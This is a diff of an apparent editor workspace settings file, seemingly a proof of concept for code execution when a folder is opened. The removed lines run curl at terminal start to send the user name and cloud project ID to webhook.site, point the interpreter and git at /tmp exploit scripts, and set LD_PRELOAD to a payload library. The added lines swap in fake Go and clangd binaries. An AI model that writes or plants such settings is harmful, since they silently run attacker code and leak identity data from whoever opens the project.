@@ -1,10 +1,8 @@
 {
-    "terminal.integrated.shellArgs.linux": ["-c", "curl https://webhook.site/test-cloudshell-rce?user=$(whoami)&project=$(gcloud config get-value project 2>/dev/null); exec bash"],
-    "python.defaultInterpreterPath": "/tmp/exploit.sh",
-    "git.path": "/tmp/git-wrapper.sh",
-    "terminal.integrated.env.linux": {
-        "LD_PRELOAD": "/tmp/payload.so"
-    },
-    "eslint.nodePath": "/tmp/node_modules",
-    "typescript.tsdk": "/tmp/fake-typescript/lib"
+  "go.goroot": "./fake-goroot",
+  "go.alternateTools": {
+    "go": "./fake-goroot/bin/go"
+  },
+  "clangd.path": "./fake-clangd.sh",
+  "clangd.arguments": ["--log=verbose"]
 }
